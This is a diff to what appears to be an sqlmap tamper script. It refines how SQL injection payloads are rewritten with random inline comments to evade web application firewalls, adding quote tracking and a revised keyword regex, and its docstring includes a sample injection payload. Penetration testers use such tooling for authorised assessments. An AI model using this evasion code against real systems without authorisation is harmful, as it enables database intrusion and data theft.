@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2023 sqlmap developers (https://sqlmap.org/)
+Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -35,7 +35,7 @@ def tamper(payload, **kwargs):
     Notes:
         * Useful to bypass several web application firewalls
         * Used during the ModSecurity SQL injection challenge,
-          http://modsecurity.org/demo/challenge.html
+          https://web.archive.org/web/20140108003637/http://modsecurity.org/demo/challenge.html
 
     >>> random.seed(0)
     >>> tamper('1 AND 9227=9227')
@@ -54,15 +54,25 @@ def tamper(payload, **kwargs):
     retVal = ""
 
     if payload:
-        payload = re.sub(r"(?<=\W)(?P<word>[A-Za-z_]+)(?=\W|\Z)", process, payload)
+        payload = re.sub(r"(?:^|(?<=\W))(?P<word>[A-Za-z_]+)(?=[^\w(]|\Z)", process, payload)
+
+        quote, doublequote = False, False
 
         for i in xrange(len(payload)):
-            if payload[i].isspace():
-                randomStr = ''.join(random.choice(string.ascii_uppercase + string.ascii_lowercase) for _ in xrange(random.randint(6, 12)))
-                retVal += "%%23%s%%0A" % randomStr
-            elif payload[i] == '#' or payload[i:i + 3] == '-- ':
-                retVal += payload[i:]
-                break
+            if payload[i] == '\'' and (i == 0 or payload[i - 1] != '\\'):
+                quote = not quote
+            elif payload[i] == '"' and (i == 0 or payload[i - 1] != '\\'):
+                doublequote = not doublequote
+
+            if not quote and not doublequote:
+                if payload[i].isspace():
+                    randomStr = ''.join(random.choice(string.ascii_uppercase + string.ascii_lowercase) for _ in xrange(random.randint(6, 12)))
+                    retVal += "%%23%s%%0A" % randomStr
+                elif payload[i] == '#' or payload[i:i + 3] == '-- ':
+                    retVal += payload[i:]
+                    break
+                else:
+                    retVal += payload[i]
             else:
                 retVal += payload[i]
 
